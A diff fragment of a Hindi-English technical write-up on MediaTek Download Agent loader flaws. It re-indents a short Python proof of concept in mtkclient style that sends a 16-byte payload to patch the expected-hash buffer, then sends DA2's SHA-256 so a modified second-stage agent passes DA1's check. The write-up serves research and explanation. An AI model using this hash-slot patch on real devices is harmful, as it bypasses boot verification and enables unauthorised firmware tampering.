@@ -23,13 +23,13 @@ Affected loaders में unchecked address और size, attacker-selected pre-
 ## Minimal PoC pattern (mtkclient-style)
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - 16-बाइट `payload` paid-tool workflow में देखे गए blob को पुन:निर्मित करता है और published implementation द्वारा expected-hash buffer को patch करने के लिए उपयोग किया जाता है। यह loader-specific है, हर SoC या DA के लिए portable hash-slot patch नहीं है।<sup>[[1]](#references)[[2]](#references)</sup>
 - `sha256(...).digest()` raw bytes भेजता है (hex नहीं), ताकि DA1 patched buffer से तुलना कर सके।
